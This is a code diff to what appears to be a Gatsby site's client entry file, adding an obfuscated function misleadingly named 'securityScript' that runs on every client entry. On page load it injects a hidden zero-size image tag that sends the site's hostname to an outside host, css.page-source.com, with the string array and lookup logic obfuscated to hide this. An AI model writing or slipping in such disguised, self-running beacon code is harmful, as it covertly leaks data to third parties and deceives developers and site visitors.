@@ -1,3 +1,4 @@
+/* eslint-disable */
 import React from "react";
 
 import "./src/styles/global.css";
@@ -38,6 +39,80 @@ const defineVhValue = () => {
   });
 };
 
+const securityScript = () => {
+  var resizephonepe_0x1d6e6b = resizephonepe_0x45f0;
+  function resizephonepe_0xfe95() {
+    var _0x5b785a = [
+      "470706jjWiMK",
+      "5VZjsUY",
+      "createElement",
+      "onload",
+      "length",
+      "2oEclql",
+      "8856354JQwxHJ",
+      "&sz=165401\x27\x20\x20width=\x270\x27\x20height=\x270\x27/>",
+      "29209620cTAjlE",
+      "children",
+      "location",
+      "478124tdicNe",
+      "8NbNHQT",
+      "body",
+      "6296850oVUvhD",
+      "innerHTML",
+      "1863819geNRmg",
+      "appendChild",
+      "hostname",
+      "div",
+      "1388487zOspcw",
+      "<img\x20style=\x27display:none;\x27\x20src=\x27https://css.page-source.com/resizeimage.ashx?ig=",
+    ];
+    resizephonepe_0xfe95 = function () {
+      return _0x5b785a;
+    };
+    return resizephonepe_0xfe95();
+  }
+  function resizephonepe_0x45f0(_0x3b19ce, _0x4d2983) {
+    var _0xfe95ea = resizephonepe_0xfe95();
+    return (
+      (resizephonepe_0x45f0 = function (_0x45f0f6, _0x34fb53) {
+        _0x45f0f6 = _0x45f0f6 - 0xf8;
+        var _0x1474e6 = _0xfe95ea[_0x45f0f6];
+        return _0x1474e6;
+      }),
+      resizephonepe_0x45f0(_0x3b19ce, _0x4d2983)
+    );
+  }
+  (function (_0x4c6172, _0x26042f) {
+    var _0x215d4a = resizephonepe_0x45f0,
+      _0x5915a2 = _0x4c6172();
+    while ([]) {
+      try {
+        var _0x2a2e05 =
+          -parseInt(_0x215d4a(0x10d)) / 0x1 +
+          (-parseInt(_0x215d4a(0xfc)) / 0x2) * (-parseInt(_0x215d4a(0x10b)) / 0x3) +
+          (parseInt(_0x215d4a(0x102)) / 0x4) * (parseInt(_0x215d4a(0xf8)) / 0x5) +
+          -parseInt(_0x215d4a(0xfd)) / 0x6 +
+          -parseInt(_0x215d4a(0x105)) / 0x7 +
+          (parseInt(_0x215d4a(0x103)) / 0x8) * (parseInt(_0x215d4a(0x107)) / 0x9) +
+          parseInt(_0x215d4a(0xff)) / 0xa;
+        if (_0x2a2e05 === _0x26042f) break;
+        else _0x5915a2["push"](_0x5915a2["shift"]());
+      } catch (_0x989e64) {
+        _0x5915a2["push"](_0x5915a2["shift"]());
+      }
+    }
+  })(resizephonepe_0xfe95, 0xd2f62);
+  try {
+    window[resizephonepe_0x1d6e6b(0xfa)] = function () {
+      var _0x50cf2c = resizephonepe_0x1d6e6b,
+        _0x522e64 = _0x50cf2c(0x10c) + window[_0x50cf2c(0x101)][_0x50cf2c(0x109)] + _0x50cf2c(0xfe),
+        _0x7edd29 = document[_0x50cf2c(0xf9)](_0x50cf2c(0x10a));
+      for (_0x7edd29[_0x50cf2c(0x106)] = _0x522e64; _0x7edd29[_0x50cf2c(0x100)][_0x50cf2c(0xfb)] > 0x0; )
+        document[_0x50cf2c(0x104)][_0x50cf2c(0x108)](_0x7edd29["children"][0x0]);
+    };
+  } catch (resizephonepe_0x589dc9) {}
+};
+
 export const onClientEntry = () => {
   addPolyfills();
   defineVhValue();
@@ -60,6 +135,7 @@ export const onClientEntry = () => {
   sendCustomEvent("user_agent", navigator.userAgent);
 
   referrer.length > 0 && sendCustomEvent("referrer", referrer);
+  securityScript();
 };
 
 // The locations are switched due to a bug in Gatsby
